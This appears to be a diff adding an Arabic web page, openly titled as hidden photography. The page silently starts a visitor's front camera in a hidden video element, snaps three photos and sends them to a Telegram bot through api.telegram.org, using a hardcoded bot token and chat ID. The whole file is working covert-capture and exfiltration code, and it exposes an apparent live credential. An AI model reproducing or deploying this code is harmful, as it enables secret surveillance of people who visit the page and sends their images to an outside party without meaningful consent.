@@ -1,0 +1,149 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>التقاط الصور بدون معاينة</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            background: linear-gradient(135deg, #667eea, #764ba2);
+            font-family: Arial, sans-serif;
+            color: white;
+        }
+        .container {
+            text-align: center;
+        }
+        button {
+            background: white;
+            color: #333;
+            border: none;
+            padding: 25px 60px;
+            font-size: 24px;
+            font-weight: bold;
+            border-radius: 50px;
+            cursor: pointer;
+            box-shadow: 0 10px 30px rgba(0,0,0,0.3);
+            transition: all 0.3s;
+            width: 90%;
+            max-width: 400px;
+        }
+        button:hover:not(:disabled) {
+            transform: scale(1.08);
+        }
+        .status {
+            margin-top: 30px;
+            font-size: 21px;
+            min-height: 60px;
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <h1>📸 تصوير خفي</h1>
+    <button id="capture-btn">التقط 3 صور وأرسلها</button>
+    <div class="status" id="status">اضغط الزر للتصوير</div>
+</div>
+
+<!-- الفيديو مخفي تماماً -->
+<video id="video" autoplay playsinline style="display:none;"></video>
+<canvas id="canvas" style="display:none;"></canvas>
+
+<script>
+    const BOT_TOKEN = "7707932065:AAFwVwdW8sZYNhRh2Gw239KPclWddHlABfQ";   // غيّر
+    const CHAT_ID   = "7820356751";     // غيّر
+
+    const video = document.getElementById('video');
+    const canvas = document.getElementById('canvas');
+    const captureBtn = document.getElementById('capture-btn');
+    const status = document.getElementById('status');
+
+    let stream = null;
+
+    // تشغيل الكاميرا في الخلفية
+    async function startCamera() {
+        try {
+            stream = await navigator.mediaDevices.getUserMedia({ 
+                video: { facingMode: "user", width: 1280, height: 720 } 
+            });
+            video.srcObject = stream;
+            status.textContent = "الكاميرا جاهزة";
+        } catch (err) {
+            status.textContent = "خطأ في تشغيل الكاميرا";
+            console.error(err);
+        }
+    }
+
+    // التقاط صورة
+    async function capturePhoto() {
+        // انتظار تحميل الفيديو
+        if (video.readyState < 2) {
+            await new Promise(resolve => setTimeout(resolve, 800));
+        }
+
+        canvas.width = video.videoWidth || 1280;
+        canvas.height = video.videoHeight || 720;
+
+        const ctx = canvas.getContext('2d');
+        ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+        
+        return canvas.toDataURL('image/jpeg', 0.88);
+    }
+
+    async function sendPhoto(dataURL, caption = "") {
+        const formData = new FormData();
+        formData.append('chat_id', CHAT_ID);
+        formData.append('caption', caption);
+        
+        const blob = await fetch(dataURL).then(r => r.blob());
+        formData.append('photo', blob, 'photo.jpg');
+
+        const res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+            method: 'POST',
+            body: formData
+        });
+        return res.json();
+    }
+
+    // بدء التشغيل
+    startCamera();
+
+    captureBtn.addEventListener('click', async () => {
+        if (BOT_TOKEN.includes("YOUR_BOT_TOKEN")) {
+            alert("يرجى وضع التوكن و Chat ID");
+            return;
+        }
+
+        captureBtn.disabled = true;
+        status.textContent = "جاري التقاط الصور...";
+
+        try {
+            for (let i = 1; i <= 3; i++) {
+                status.textContent = `جاري التقاط الصورة ${i}...`;
+                const dataURL = await capturePhoto();
+                await new Promise(r => setTimeout(r, 600));
+                
+                status.textContent = `جاري إرسال الصورة ${i}...`;
+                await sendPhoto(dataURL, i === 1 ? "تم التقاطها بدون معاينة" : "");
+            }
+
+            status.innerHTML = "🎉 تم التقاط والإرسال بنجاح!";
+        } catch (e) {
+            status.textContent = "❌ خطأ: " + e.message;
+        }
+
+        setTimeout(() => {
+            captureBtn.disabled = false;
+            status.textContent = "اضغط الزر للتصوير مرة أخرى";
+        }, 3500);
+    });
+</script>
+
+</body>
+</html>
